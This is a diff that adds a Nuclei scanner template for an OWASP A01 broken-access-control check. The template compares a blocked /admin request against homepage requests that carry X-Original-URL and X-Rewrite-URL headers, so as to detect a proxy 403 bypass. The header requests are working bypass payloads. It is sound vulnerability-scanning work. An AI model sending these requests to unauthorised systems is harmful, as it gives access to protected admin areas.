@@ -1,0 +1,54 @@
+id: owasp-a01-403-header-bypass
+
+info:
+  name: OWASP A01 - Broken Access Control (403 bypass via URL rewrite headers)
+  author: zerosec
+  severity: high
+  description: |
+    A protected path (default /admin) returns 403/401 on a normal request, but a request to /
+    carrying X-Original-URL or X-Rewrite-URL returns 200 with a body that differs from the
+    homepage. This means a reverse proxy enforces access control on the request line while the
+    backend routes on the header.
+    False-positive guard: 4 requests are compared with req-condition. A server that ignores the
+    header returns the homepage, whose length equals the baseline, so it does not match.
+  reference:
+    - https://owasp.org/Top10/2025/
+  tags: owasp-a01,access-control,bypass
+  metadata:
+    usage: 'nuclei -t A01-access-control-header-bypass.yaml -u https://target -var protected=/admin'
+
+variables:
+  protected: "/admin"
+
+http:
+  - raw:
+      - |
+        GET {{protected}} HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        GET / HTTP/1.1
+        Host: {{Hostname}}
+
+      - |
+        GET / HTTP/1.1
+        Host: {{Hostname}}
+        X-Original-URL: {{protected}}
+
+      - |
+        GET / HTTP/1.1
+        Host: {{Hostname}}
+        X-Rewrite-URL: {{protected}}
+
+    req-condition: true
+    matchers-condition: or
+    matchers:
+      - type: dsl
+        name: x-original-url
+        dsl:
+          - "(status_code_1 == 403 || status_code_1 == 401) && status_code_3 == 200 && len(body_3) > 0 && len(body_3) != len(body_2)"
+
+      - type: dsl
+        name: x-rewrite-url
+        dsl:
+          - "(status_code_1 == 403 || status_code_1 == 401) && status_code_4 == 200 && len(body_4) > 0 && len(body_4) != len(body_2)"
